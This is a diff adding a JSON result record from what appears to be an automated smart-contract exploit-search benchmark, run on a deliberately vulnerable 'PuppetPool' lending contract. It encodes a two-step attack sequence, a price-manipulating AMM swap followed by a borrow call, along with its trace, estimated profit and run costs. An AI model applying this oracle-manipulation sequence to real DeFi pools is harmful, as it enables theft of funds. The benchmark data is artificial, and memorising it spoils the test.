@@ -1,0 +1,87 @@
+{
+  "schema_version": 1,
+  "protocol_id": "rq3-heldout-v1",
+  "sample_id": "puppet/Vuln_PuppetPool.vy",
+  "dataset_version": "961130b4b17c",
+  "engine_version": "22ce12ecf497db269cf6da9acbcb0ec26217f6d7",
+  "mode": "D",
+  "seed": 0,
+  "budget_sequences": 3000,
+  "is_mock": false,
+  "status": "found",
+  "findings": [],
+  "evidence": {
+    "oracle": "O1",
+    "profit_usd": 88951.18058681507,
+    "victim_loss_usd": 0.0,
+    "oracle_reproduced": true,
+    "ground_truth_validated": false,
+    "replay_validation_status": "oracle_only",
+    "target_functions": [
+      "borrow"
+    ],
+    "actions": [
+      {
+        "k": "swap",
+        "by": "attacker",
+        "token": "DVT",
+        "amount": {
+          "$view": [
+            "WETH",
+            {
+              "$bytes": "18160ddd"
+            },
+            null
+          ]
+        }
+      },
+      {
+        "k": "call",
+        "by": "agent",
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "borrow(uint256,address)"
+          }
+        },
+        "args": [
+          {
+            "$tuple": [
+              "bal",
+              "ETH",
+              "self"
+            ]
+          },
+          {
+            "$tuple": [
+              "a",
+              "self"
+            ]
+          }
+        ],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "5000000000000000000"
+            }
+          ]
+        }
+      }
+    ],
+    "trace": [
+      "attacker: amm.swap(DVT, view:18160ddd())",
+      "agent: target.borrow(balance(ETH, self), self) value=5e18"
+    ],
+    "poc_path": "rq3/results_v1_sync/poc/puppet__Vuln_PuppetPool__D_seed0.json"
+  },
+  "cost": {
+    "setup_seconds": 1.924,
+    "static_seconds": 0.0,
+    "dynamic_seconds": 35.847,
+    "total_seconds": 37.7716,
+    "sequences_executed": 1974,
+    "transactions_executed": 8932
+  },
+  "error": null
+}
